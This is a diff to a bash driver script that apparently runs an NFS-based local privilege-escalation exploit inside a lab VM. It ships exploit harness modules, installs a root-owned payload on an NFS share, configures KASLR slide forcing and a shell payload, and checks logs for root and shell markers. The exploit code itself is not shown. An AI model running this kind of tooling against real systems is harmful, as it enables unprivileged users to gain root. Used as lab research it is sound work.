@@ -1,12 +1,21 @@
 #!/usr/bin/env bash
-# TF-B (tf2) driver for inst-1 ONLY.  Never touches inst-2/3/4 and never runs
+# TF-2 driver for inst-1 ONLY.  Never touches inst-2/3/4 and never runs
 # `multi.sh down`.  It starts inst-1 if the host reconciler killed it (the only
 # unavoidable `up`, with no argument other than 1), forces a single online CPU
-# (VM_CPUS=1 semantics), installs the proof script, runs one end-game boot and
-# pulls every artefact back to the HOST immediately (the reconciler can kill
-# the qemu at any moment).
+# (VM_CPUS=1 semantics), installs the payload, runs one end-game boot and pulls
+# every artefact back to the HOST immediately (the reconciler can kill the
+# qemu at any moment).
+#
+# The ATTACK path is unprivileged: the harness runs as `lab` (uid 1000), no
+# sudo.  sudo is used only for lab scaffolding (container up, installing the
+# root-owned payload script, cleaning proofs, reading dmesg).  TF_KC=1 is the
+# one exception: kcore/kallsyms instrumentation needs root.
 #
 # usage: experiments/tf2_drive.sh <boot-id> [endgame|march] [VAR=val ...]
+#   examples:
+#     experiments/tf2_drive.sh i60 endgame
+#     experiments/tf2_drive.sh i61 endgame TF_PAYLOAD=shell TF_SHELL_TIMEOUT=20
+#     experiments/tf2_drive.sh i62 endgame TF_KC=1 TF_SLIDE_FORCE=0x3ac00000
 set -uo pipefail
 cd "$(dirname "$0")/.."
 BOOT=${1:?boot id}
@@ -30,30 +39,57 @@ if [ "${TF_RESET:-0}" = 1 ]; then
   ./lab/multi.sh reset 1 >/tmp/tf2_reset_$BOOT.log 2>&1 || tail -3 /tmp/tf2_reset_$BOOT.log
 fi
 
+# ---- lab scaffolding (the only root steps besides dmesg) -------------------
 ssh $SSH -i $KEY -p 2223 lab@127.0.0.1 \
   'sudo -n /root/nfs2root-lab/guest-setup.sh container-up >/dev/null 2>&1 ||
    sudo -n lxc-start -n nfsd 2>/dev/null; sleep 2;
    sudo -n lxc-attach -n nfsd -- sh -c "echo 300 > /proc/fs/nfsd/nfsv4leasetime" 2>/dev/null;
    for c in 1 2 3; do sudo -n sh -c "echo 0 > /sys/devices/system/cpu/cpu$c/online" 2>/dev/null; done; nproc'
 
-scp $SSH -i $KEY -P 2223 experiments/tf2_endgame2.py lab@127.0.0.1:$G/ >/dev/null
-scp $SSH -i $KEY -P 2223 /tmp/x_script.sh lab@127.0.0.1:/tmp/x_script.sh >/dev/null 2>&1
+# ---- harness modules: every import must be shipped on every run -----------
+for f in tf2_endgame2.py tf2_slide.py slide2.py tf2_probe.py; do
+  [ -f experiments/$f ] || { echo "[drive] missing experiments/$f"; exit 1; }
+  scp $SSH -i $KEY -P 2223 experiments/$f lab@127.0.0.1:$G/ >/dev/null || exit 1
+done
+scp $SSH -i $KEY -P 2223 experiments/tf2_payload.sh lab@127.0.0.1:/tmp/tf2_payload.sh >/dev/null || exit 1
+
 ssh $SSH -i $KEY -p 2223 lab@127.0.0.1 \
-  'sudo -n install -m 755 -o root -g root /tmp/x_script.sh /srv/nfs/shared/x;
-   sudo -n rm -f /srv/nfs/shared/p /tmp/p; sudo -n dmesg -c >/dev/null'
+  'sudo -n install -m 755 -o root -g root /tmp/tf2_payload.sh /srv/nfs/shared/x;
+   sudo -n rm -f /srv/nfs/shared/p /srv/nfs/shared/out /tmp/p /tmp/tf_shell /tmp/tf_cmd;
+   sudo -n dmesg -c >/dev/null'
+# the unprivileged attacker configures the payload through world-readable /tmp
+if [ -n "${TF_CMD_SH:-}" ]; then
+  printf '%s\n' "$TF_CMD_SH" | ssh $SSH -i $KEY -p 2223 lab@127.0.0.1 \
+    'cat > /tmp/tf_cmd; chmod 644 /tmp/tf_cmd'
+fi
 
 ENVS=""
 for kv in "$@"; do ENVS="$ENVS $kv"; done
 echo "[drive] boot=$BOOT mode=$MODE env:$ENVS"
-ssh $SSH -i $KEY -p 2223 lab@127.0.0.1 \
-  "cd $G && sudo -n env $ENVS BOOT_ID=$BOOT python3 ./tf2_endgame2.py 10.0.3.50 2049 $MODE > tf2_$BOOT.log 2>&1; echo rc=\$?;
-   sudo -n cat /srv/nfs/shared/p 2>/dev/null | head -6;
-   sudo -n cat /tmp/p 2>/dev/null | head -6;
-   sudo -n dmesg | tail -30 > /tmp/tf2_dmesg_$BOOT.txt"
+RUN="env $ENVS BOOT_ID=$BOOT python3 ./tf2_endgame2.py 10.0.3.50 2049 $MODE"
+case " $ENVS " in
+  *" TF_KC=1 "*|*" TF_KC=yes "*|*" TF_KC=true "*)
+     RUN="sudo -n $RUN"; echo "[drive] TF_KC=1 -> instrumented run (root, kcore)" ;;
+esac
+# The box can wedge a few seconds after the trigger (post-trigger oops), which
+# also kills sshd: stream the harness output to the host so the [J] records
+# survive even when scp no longer can.  A second short ssh session then grabs
+# the proof/dmesg if the guest is still alive.
+set -o pipefail
+ssh -o ConnectTimeout=10 $SSH -i $KEY -p 2223 lab@127.0.0.1 \
+  "cd $G && $RUN; echo rc=\$?" 2>&1 | tee experiments/tf2_$BOOT.log
+echo "[drive] harness stream rc=${PIPESTATUS[0]}"
+timeout 30 ssh -o ConnectTimeout=6 $SSH -i $KEY -p 2223 lab@127.0.0.1 \
+  'sudo -n cat /srv/nfs/shared/p 2>/dev/null | head -8;
+   echo ---OUT---
+   sudo -n cat /srv/nfs/shared/out 2>/dev/null | head -20;
+   sudo -n dmesg | tail -40 > /tmp/tf2_dmesg_'"$BOOT"'.txt' 2>/dev/null
 
+# pull whatever is still reachable
 for f in tf2_$BOOT.log tf2_$BOOT.jsonl; do
   scp $SSH -i $KEY -P 2223 lab@127.0.0.1:$G/$f experiments/ 2>/dev/null
 done
 scp $SSH -i $KEY -P 2223 lab@127.0.0.1:/tmp/tf2_dmesg_$BOOT.txt experiments/ 2>/dev/null
 ls -l experiments/tf2_$BOOT.log experiments/tf2_$BOOT.jsonl 2>/dev/null
+grep -a -m2 -E '\[ROOT\]|\[SH\]' experiments/tf2_$BOOT.log 2>/dev/null
 tail -4 experiments/tf2_dmesg_$BOOT.txt 2>/dev/null
